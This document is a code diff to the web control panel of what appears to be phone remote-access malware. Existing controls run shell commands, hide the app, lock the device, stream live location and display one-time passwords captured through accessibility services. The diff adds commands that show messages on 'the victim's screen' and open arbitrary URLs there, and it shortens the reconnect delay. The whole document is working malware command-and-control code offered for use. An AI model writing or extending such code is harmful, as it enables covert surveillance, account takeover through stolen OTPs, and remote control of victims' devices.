@@ -234,7 +234,6 @@ PANEL_HTML = r"""<!doctype html>
   --grad2:linear-gradient(135deg,#22c55e,#16a34a);
   --grad3:linear-gradient(135deg,#f59e0b,#ea580c);
   --grad5:linear-gradient(135deg,#3b82f6,#2563eb);
-  --grad6:linear-gradient(135deg,#a855f7,#7c3aed);
   --shadow:0 8px 32px rgba(0,0,0,.4);
   --r:14px;
 }
@@ -600,6 +599,8 @@ audio{width:100%;margin-bottom:8px;border-radius:10px}
     <button onclick="openShell()"><span class="ico">🖥️</span>Shell</button>
     <button onclick="send('hide_app')"><span class="ico">🙈</span>Hide App</button>
     <button onclick="send('show_app')"><span class="ico">👀</span>Show App</button>
+    <button onclick="openToast()"><span class="ico">💬</span>Toast</button>
+    <button onclick="openUrl()"><span class="ico">🌐</span>Open URL</button>
   </div>
 
   <div class="row2">
@@ -715,6 +716,28 @@ audio{width:100%;margin-bottom:8px;border-radius:10px}
     <div class="acts">
       <button onclick="closeModal('shellModal')">Cancel</button>
       <button class="primary" onclick="confirmShell()">RUN</button>
+    </div>
+  </div></div>
+
+  <!-- TOAST MODAL -->
+  <div class="modal" id="toastModal"><div class="box">
+    <h3>💬 Send Toast</h3>
+    <p>Shows a toast notification on the victim's screen.</p>
+    <input id="toastVal" placeholder="Hello from Khan AI" style="letter-spacing:0;font-size:13px"/>
+    <div class="acts">
+      <button onclick="closeModal('toastModal')">Cancel</button>
+      <button class="primary" onclick="confirmToast()">SEND</button>
+    </div>
+  </div></div>
+
+  <!-- URL MODAL -->
+  <div class="modal" id="urlModal"><div class="box">
+    <h3>🌐 Open URL</h3>
+    <p>Opens URL in default browser.</p>
+    <input id="urlVal" placeholder="https://google.com" style="letter-spacing:0;font-size:13px"/>
+    <div class="acts">
+      <button onclick="closeModal('urlModal')">Cancel</button>
+      <button class="primary" onclick="confirmUrl()">OPEN</button>
     </div>
   </div></div>
 
@@ -859,7 +882,7 @@ function connect() {
     connEl.textContent = `Disconnected (${e.code}) — retrying`;
     connEl.classList.remove('connected');
     connPill.textContent = '● offline'; connPill.className = 'pill off';
-    retryTimer = setTimeout(connect, 1000);
+    retryTimer = setTimeout(connect, 500);
   };
   ws.onerror = () => { connEl.textContent = 'Connection error'; };
   ws.onmessage = e => {
@@ -948,7 +971,6 @@ function send(cmd, args={}) {
   addLog(`→ ${cmd} → ${devices.get(selected) || selected}`, 'info');
 }
 
-// MODALS
 function openLock() { document.getElementById('lockModal').classList.add('on'); }
 function closeLock() { document.getElementById('lockModal').classList.remove('on'); }
 function confirmLock() {
@@ -992,8 +1014,19 @@ function confirmShell() {
   if (cmd) send('shell', {cmd});
   closeModal('shellModal');
 }
+function openToast() { document.getElementById('toastModal').classList.add('on'); }
+function confirmToast() {
+  const m = document.getElementById('toastVal').value.trim();
+  if (m) send('toast', {msg: m});
+  closeModal('toastModal');
+}
+function openUrl() { document.getElementById('urlModal').classList.add('on'); }
+function confirmUrl() {
+  const u = document.getElementById('urlVal').value.trim();
+  if (u) send('open_url', {url: u});
+  closeModal('urlModal');
+}
 
-// LIVE
 let liveActive = null, liveFrameCount = 0;
 function startLive(cmd, mode, args) {
   if (!selected) return addLog('No device online', 'err');
@@ -1044,7 +1077,6 @@ function showLiveLocation(d) {
   stat.textContent = `● LIVE — ${liveFrameCount} location(s) received`;
 }
 
-// A11Y RENDER
 function renderA11yOtps(list) {
   const box = document.getElementById('a11yBox'), el = document.getElementById('a11yList');
   box.style.display = 'block';
